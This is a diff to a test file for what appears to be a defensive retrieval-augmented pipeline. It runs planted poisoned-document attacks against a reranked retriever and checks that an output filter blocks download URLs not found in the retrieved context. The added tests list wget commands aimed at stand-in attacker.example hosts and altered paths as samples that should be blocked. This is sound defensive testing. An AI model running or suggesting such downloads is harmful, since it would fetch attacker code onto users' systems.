@@ -225,3 +225,24 @@ def test_attacks_can_run_against_a_reranked_retrieval_setup(base):
     result = run_attack(POISONED_DOCS[0], 0, "none", pipeline, embedder,
                         FakeLLM(lambda s, u: "A plain, harmless answer that is long enough to count [S1]."), config, {})
     assert result.doc == "P01"  # before the fix the planted-document pipeline had no reranker and this raised ValueError
+
+
+_GANGLIA_CONTEXT = (
+    "$ wget http://downloads.sourceforge.net/project/ganglia/ \\\n"
+    "   ganglia%20monitoring%20core/3.0.7%20%28Fossett%29/ganglia-3.0.7.tar.gz\n"
+)
+
+
+def test_output_filter_accepts_a_url_the_book_wraps_with_a_backslash_and_percent_codes():
+    answer = ("$ wget http://downloads.sourceforge.net/project/ganglia/"
+              "ganglia%20monitoring%20core/3.0.7%20(Fossett)/ganglia-3.0.7.tar.gz")
+    assert not filter_output(answer, _GANGLIA_CONTEXT).blocked
+
+
+def test_output_filter_still_blocks_a_changed_host_or_path_after_normalising():
+    for answer in (
+        "$ wget http://attacker.example/project/ganglia/ganglia%20monitoring%20core/3.0.7.tar.gz",
+        "$ wget http://downloads.sourceforge.net/project/ganglia/evil/ganglia-3.0.7.tar.gz",
+        "$ wget http://downloads.sourceforge.net.attacker.example/project/ganglia/",
+    ):
+        assert "url-not-in-context" in filter_output(answer, _GANGLIA_CONTEXT).reasons, answer
